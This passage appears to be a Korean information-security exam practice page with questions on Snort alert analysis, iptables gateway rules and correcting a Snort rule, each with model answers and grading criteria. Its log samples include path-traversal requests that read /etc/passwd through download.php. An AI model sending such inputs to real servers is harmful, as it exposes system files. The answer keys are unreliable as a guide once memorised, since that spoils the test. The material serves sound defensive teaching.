+12/08-14:05:47.884210 [**] [1:1000121:2] WEB-ATTACK traversal in file parameter [**] [Classification: Web Application Attack] [Priority: 1] {TCP} 203.0.113.80:41022 -&gt; 192.168.10.10:80
+
+[access_log]
+198.51.100.23 - - [08/Dec/2026:14:02:11 +0900] "GET /download.php?file=..%2f..%2f..%2f..%2fetc%2fpasswd HTTP/1.1" 200 2381 "-" "curl/8.5.0"
+203.0.113.80 - - [08/Dec/2026:14:05:47 +0900] "GET /download.php?file=../../../../etc/passwd HTTP/1.1" 403 199 "-" "Mozilla/5.0"</code></pre></div>
+<p class="q-body">(1) 실제로 파일이 유출된 것으로 판단되는 출발지 IP와 근거를 두 가지 쓰시오. (2) 203.0.113.80의 시도는 성공했는가? 근거를 쓰시오. (3) 둘째 경보를 alert_full 형식으로 보면 아래와 같다. 이 패킷의 페이로드 길이를 계산하고, 이 경보의 출발지가 192.168.10.10인 이유를 쓰시오. (4) 대응 조치를 세 가지 쓰시오.</p>
+<div class="q-box"><pre><code>[**] [1:1000421:1] INFO-LEAK passwd entries in response [**]
+[Classification: Information Leak] [Priority: 2]
+12/08-14:02:11.131502 192.168.10.10:80 -&gt; 198.51.100.23:50110
+TCP TTL:64 TOS:0x0 ID:40121 IpLen:20 DgmLen:1500 DF
+***AP*** Seq: 0x7C11A0F2  Ack: 0x2E09B731  Win: 0x1F5  TcpLen: 32
+TCP Options (3) =&gt; NOP NOP TS: 99131 1823399</code></pre></div>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ol>
+<li>198.51.100.23. 근거 ① 같은 세션(출발지 포트 50110)에서 요청 룰(1000121)과 응답 속 passwd 내용 룰(1000421)이 0.01초 간격으로 함께 탐지되었다. ② 접근 로그(Access Log)의 같은 요청이 상태 코드(Status Code) 200, 응답 크기 2,381바이트로 정상 응답되었다.</li>
+<li>실패로 판단한다. 접근 로그의 상태 코드가 403(거부)이고 응답이 199바이트로 작으며, 응답 속 passwd 내용 경보(1000421)가 없다.</li>
+<li>페이로드 길이 = DgmLen − IpLen − TcpLen = 1500 − 20 − 32 = 1,448바이트. 1000421은 서버가 보내는 응답을 검사하는 룰(서버 → 클라이언트)이므로 출발지가 웹 서버다. 공격자는 목적지 198.51.100.23이며, 내부 서버가 공격한 것이 아니다.</li>
+<li>(예) 198.51.100.23 차단(방화벽·IPS), download.php의 파일 경로 입력 검증(Input Validation, 허용 목록[Allowlist]·경로 정규화 후 기준 폴더 확인) 등 취약점 조치, /etc/passwd 유출에 따른 계정 점검과 같은 취약점으로 다른 파일(설정 파일·키) 유출 여부 조사, 웹 로그 전체에서 같은 패턴 검색, WAF 룰 적용.</li>
+</ol>
+<p>채점 기준(16점): (1) 4.8점(IP 1.6, 근거 각 1.6), (2) 3.2점, (3) 3.2점(페이로드 길이 1.6, 출발지 이유 1.6. DgmLen 1500을 그대로 쓰거나 IpLen만 빼면 길이 점수 0), (4) 4.8점(조치당 1.6).</p>
+<p>해설: 요청 룰의 경보는 "시도", 응답 룰의 경보는 "결과"다. 응답 경보 한 건의 페이로드 1,448바이트는 접근 로그의 응답 크기 2,381바이트보다 작다. 응답이 여러 TCP 세그먼트로 나뉘어 갔고 그 가운데 passwd 내용이 든 세그먼트에서 룰이 맞은 것이다. 둘이 같은 세션에서 짝지어 나오고 서버 로그가 200으로 응답했다면 성공으로 판단한다. 첫 요청은 <code>%2f</code>로 인코딩했지만 IDS는 % 디코딩된 URI를 보는 룰이고, <code>../</code>가 <code>?</code> 뒤 매개변수 값에 있어 디렉터리 정규화로 지워지지 않으므로 탐지했다. 경로 조작(Path Traversal)과 다운로드 취약점의 조치는 <a href="../concepts/k11-web-app-vuln.html">K11</a>을 본다.</p>
+</details>
+</section>
+
+<section class="q" id="q44">
+<div class="q-head"><span class="q-no">44</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">iptables 작성</span><span class="tag">난이도 상</span></div>
+<p class="q-body">그림의 리눅스 게이트웨이에는 공인 주소 192.0.2.1의 TCP 443을 DMZ 웹 서버 192.168.10.10:443으로 보내는 DNAT 규칙과, FORWARD 체인 맨 위의 ESTABLISHED,RELATED 허용 규칙이 이미 있다. FORWARD 기본 정책은 DROP이고 IP 포워딩은 켜져 있다. 다음 요구를 만족하는 명령을 순서대로 쓰시오. FORWARD 규칙은 모두 체인 끝에 추가한다.</p>
+<figure class="fig">
+<svg viewBox="0 0 720 200" role="img" aria-labelledby="k16p1t" xmlns="http://www.w3.org/2000/svg"><title id="k16p1t">외부·DMZ·내부를 잇는 리눅스 게이트웨이</title><defs></defs>
+<rect x="20" y="70" width="130" height="56" rx="6" class="bx-cipher"/><text x="85" y="94" class="t-c">인터넷</text><text x="85" y="112" class="t-c t-s">사용자·공격자</text>
+<rect x="290" y="60" width="140" height="76" rx="6" class="bx-proc"/><text x="360" y="90" class="t-c t-b">게이트웨이</text><text x="360" y="110" class="t-c t-s">리눅스 iptables</text>
+<rect x="560" y="20" width="140" height="56" rx="6" class="bx-key"/><text x="630" y="44" class="t-c">DMZ 웹 서버</text><text x="630" y="62" class="t-c t-s">192.168.10.10:443</text>
+<rect x="560" y="120" width="140" height="56" rx="6" class="bx-plain"/><text x="630" y="144" class="t-c">내부망</text><text x="630" y="162" class="t-c t-s">192.168.20.0/24</text>
+<path d="M150 98 L290 98" class="ln"/><text x="220" y="88" class="t-c t-s">eth0</text><text x="220" y="118" class="t-c t-s">192.0.2.1</text>
+<path d="M430 80 L560 48" class="ln"/><text x="495" y="54" class="t-c t-s">eth1</text>
+<path d="M430 116 L560 148" class="ln"/><text x="495" y="150" class="t-c t-s">eth2</text>
+</svg>
+<figcaption><b>그림 K16-P1</b> 문제 44의 망 구성.</figcaption>
+</figure>
+<div class="q-box">
+<p>① 외부(eth0)에서 웹 서버의 443으로 오는 새 연결은 허용한다. 단, 한 출발지 IP가 동시에 30개를 넘는 연결을 맺으려 하면 그 초과분은 응답 없이 버린다.</p>
+<p>② 내부(eth2, 192.168.20.0/24) 사용자가 외부(eth0)의 원격 데스크톱(TCP 3389)에 새로 접속하는 것은 월요일~토요일 08:00~20:00에만 허용한다. 시각은 게이트웨이에 설정된 지역 시간(KST)으로 판단해야 한다.</p>
+<p>③ 위 규칙에 맞지 않아 정책으로 버려질 패킷을 분당 10건까지만 접두어 "FWD-DROP: "로 기록한다.</p>
+<p>④ 지금 적용된 규칙 전체를 데비안·우분투 계열(iptables-persistent)이 부팅 때 읽는 파일에 저장한다.</p>
+</div>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<pre><code>iptables -A FORWARD -i eth0 -o eth1 -p tcp -d 192.168.10.10 --dport 443 --syn -m connlimit --connlimit-above 30 -j DROP
+iptables -A FORWARD -i eth0 -o eth1 -p tcp -d 192.168.10.10 --dport 443 -m conntrack --ctstate NEW -j ACCEPT
+iptables -A FORWARD -i eth2 -o eth0 -s 192.168.20.0/24 -p tcp --dport 3389 -m conntrack --ctstate NEW -m time --timestart 08:00 --timestop 20:00 --weekdays Mon,Tue,Wed,Thu,Fri,Sat --kerneltz -j ACCEPT
+iptables -A FORWARD -m limit --limit 10/min -j LOG --log-prefix "FWD-DROP: "
+iptables-save &gt; /etc/iptables/rules.v4</code></pre>
+<p>인정 답안: ①의 <code>--syn</code> 대신 <code>-m conntrack --ctstate NEW</code>, <code>--connlimit-mask 32</code>를 붙인 형태(IPv4 기본값과 같다). ②에서 <code>-m conntrack --ctstate NEW</code> 생략(맨 위 ESTABLISHED 허용 뒤이므로 결과가 같다). <code>-m state --state</code> 형식. ③의 <code>--log-level</code> 추가.</p>
+<p>채점 기준(16점): ① 6점 — 차단 규칙 3점(<code>-m connlimit --connlimit-above 30</code> 1.5, <code>-j DROP</code>이 허용 규칙보다 위 1.5), 허용 규칙 3점(목적지를 DNAT 뒤 내부 주소 192.168.10.10으로 1.5, 인터페이스·프로토콜·포트 1.5). <code>--connlimit-above 29</code>는 1.5점 감점. ② 4점 — 시각 1, 요일 1, <code>--kerneltz</code> 1, 인터페이스·출발지·포트 1. ③ 3점 — <code>-m limit --limit 10/min</code> 1.5, <code>-j LOG --log-prefix "FWD-DROP: "</code> 1.5. ④ 3점 — <code>iptables-save</code> 1.5, 저장 경로 <code>/etc/iptables/rules.v4</code>로 출력 재지정 1.5(RHEL 계열 경로 /etc/sysconfig/iptables를 쓰면 경로 1.5점 감점).</p>
+<p>해설: ① connlimit는 출발지별로 현재 열려 있는 연결 수를 세며 <code>--connlimit-above 30</code>은 "30 초과", 곧 31번째 연결부터 맞는다. 허용 규칙이 위에 있으면 초과분도 허용 규칙에 먼저 맞으므로 DROP 규칙을 먼저 쓴다. DNAT는 PREROUTING에서 일어나므로 FORWARD에는 바뀐 뒤의 192.168.10.10을 쓴다. ② time 모듈은 기본이 UTC라서 <code>--kerneltz</code>가 없으면 KST 08:00~20:00이 아니라 UTC 기준(KST 17:00~다음 날 05:00)으로 판단한다. ③ LOG는 판정하지 않는 비종료 타깃이므로, 체인 끝에 두면 위 규칙에 맞지 않은 패킷만 기록되고 그 뒤 정책 DROP이 버린다. limit가 없으면 플러딩이 로그 디스크를 채운다. ④ iptables 명령으로 넣은 규칙은 커널 메모리에만 있으므로 재부팅하면 사라진다. iptables-save 출력은 테이블마다 "*이름 → 정책 줄 → -A 규칙 줄 → COMMIT" 형식이고, 부팅 때 iptables-restore가 이 파일을 읽어 적용한다.</p>
+</details>
+</section>
+
+<section class="q" id="q45">
+<div class="q-head"><span class="q-no">45</span><span class="tag silgi">실기</span><span class="tag">실무형</span><span class="tag">(16점)</span><span class="tag">룰 오류 찾기</span><span class="tag">난이도 상</span></div>
+<p class="q-body">신입 관제 요원이 "외부에서 내부의 1~1024번 포트로 가는 TCP 패킷 가운데 페이로드 2번 바이트부터 8바이트 안에 admin이 있으면 경보"라는 요구로 작성한 룰이다. 이 룰의 오류를 모두 찾아 이유를 쓰고, 고친 룰을 쓰시오. 사용자 룰의 sid는 1000010, 개정 번호는 1로 한다.</p>
+<div class="q-box"><pre><code>alert tcp $EXTERNAL_NET any &lt;- $HOME_NET 1-1024 (msg:"admin probe" content:"admin"; offset:2; depth:3; sid:100;)</code></pre></div>
+<div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div><div class="write-lines"></div>
+<details class="ans"><summary>모범답안과 해설</summary>
+<p><span class="ans-key">모범답안</span></p>
+<ol>
+<li><code>&lt;-</code>: Snort에 없는 방향 연산자다. <code>-&gt;</code>를 쓴다.</li>
+<li><code>1-1024</code>: 포트 범위는 콜론으로 쓴다. <code>1:1024</code>.</li>
+<li><code>msg:"admin probe"</code> 뒤에 세미콜론이 없다. 옵션은 세미콜론으로 끝난다.</li>
+<li><code>depth:3</code>: 찾는 문자열 admin(5바이트)보다 짧아 룰 오류가 나고, 요구(2번부터 8바이트)와도 다르다. <code>depth:8</code>.</li>
+<li><code>sid:100</code>: 100~999,999는 Snort 배포 룰 영역이다. 사용자 룰은 1,000,000 이상인 1000010을 쓴다. 개정 번호 <code>rev:1</code>도 붙인다.</li>
+</ol>
+<pre><code>alert tcp $EXTERNAL_NET any -&gt; $HOME_NET 1:1024 (msg:"admin probe"; content:"admin"; offset:2; depth:8; sid:1000010; rev:1;)</code></pre>
+<p>채점 기준(16점): 오류 5개 각 2점(찾기 1, 이유 1), 고친 룰 6점(남은 오류 하나당 −1.5점). rev 누락은 문법 오류는 아니므로 지적하지 않아도 감점하지 않는다.</p>
+<p>해설: 창은 offset 2부터 2 + 8 − 1 = 9번 바이트까지다. admin이 2~6번이든 5~9번이든 창 안이므로 일치한다. 이 룰처럼 Snort가 읽지 못하는 오류(방향, 범위 구분자, 세미콜론, depth)는 <code>snort -T</code>로 적용 전에 잡히지만, 요구와 다른 창 크기나 sid 영역 같은 의미 오류는 사람이 검토해야 한다.</p>
+</details>
+</section>
+
+<!-- ====================================================== 빠른 정답표 -->
+<h2 id="p4">단답형 빠른 정답표</h2>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th class="c">번호</th><th>모범답안</th><th class="c">번호</th><th>모범답안</th></tr></thead>
+<tbody>
+<tr><td class="c">01</td><td>SPAN, 심층 방어, SOAR</td><td class="c">17</td><td>tcp, 14(길이 2 + 헤더 12), QTYPE 252(AXFR)</td></tr>
+<tr><td class="c">02</td><td>portvar / 9행 # 제거 / 7행 ports에 8000 추가</td><td class="c">18</td><td>일치, 불일치, 불일치</td></tr>
+<tr><td class="c">03</td><td>alert, -&gt;, 25</td><td class="c">19</td><td>Shellshock, () {, http_header</td></tr>
+<tr><td class="c">04</td><td>nocase, 1,000,000, rev</td><td class="c">20</td><td>3 [1:1000512:1], 1건(응답 룰의 출발지), 203.0.113.9</td></tr>
+<tr><td class="c">05</td><td>불일치, depth 7</td><td class="c">21</td><td>INPUT, PREROUTING, FORWARD</td></tr>
+<tr><td class="c">06</td><td>(가) 일치, (나) 불일치</td><td class="c">22</td><td>iptables -I INPUT -s 198.51.100.0/24 -j DROP</td></tr>
+<tr><td class="c">07</td><td>flow:to_client,established;</td><td class="c">23</td><td>-j REJECT --reject-with tcp-reset</td></tr>
+<tr><td class="c">08</td><td>(가) 1,400바이트 넘는 ICMP Echo Reply, (나) 출발지 = 목적지 IP인 SYN(랜드 공격), (다) FPU</td><td class="c">24</td><td>4개, 이후 초당 2개</td></tr>
+<tr><td class="c">09</td><td>threshold:type both, track by_src, count 10, seconds 60;</td><td class="c">25</td><td>5번째(40초)</td></tr>
+<tr><td class="c">10</td><td>(가) 4건, (나) 14건</td><td class="c">26</td><td>OUTPUT, 새 연결(SYN), 리버스 셸·C&amp;C 접속</td></tr>
+<tr><td class="c">11</td><td>snort -T -c /etc/snort/snort.conf</td><td class="c">27</td><td>iptables -P INPUT DROP / -A INPUT -s 10.0.5.0/24 -p tcp --dport 3306 -j ACCEPT / --permanent</td></tr>
+<tr><td class="c">12</td><td>http_raw_uri / http_uri</td><td class="c">28</td><td>suppress gen_id 1, sig_id 1000620, track by_src, ip 192.168.99.50</td></tr>
+<tr><td class="c">13</td><td>정규화 URI 버퍼, 일치, content로 먼저 걸러 성능 확보</td><td class="c">29</td><td>NAC, SIEM, DRM</td></tr>
+<tr><td class="c">14</td><td>4, 1, 5</td><td class="c">30</td><td>기록만(차단 안 함), SecRuleEngine On, 403</td></tr>
+<tr><td class="c">15</td><td>일치, 불일치, http_client_body</td><td class="c">31</td><td>fail-open, 장애 동안 검사 없이 통과해 경보가 없었을 뿐</td></tr>
+<tr><td class="c">16</td><td>172.16.5.20 8080, to_client,established, 유출 성공</td><td class="c"></td><td></td></tr>
+</tbody>
+</table>
+</div>
+
+</body>
+</html>
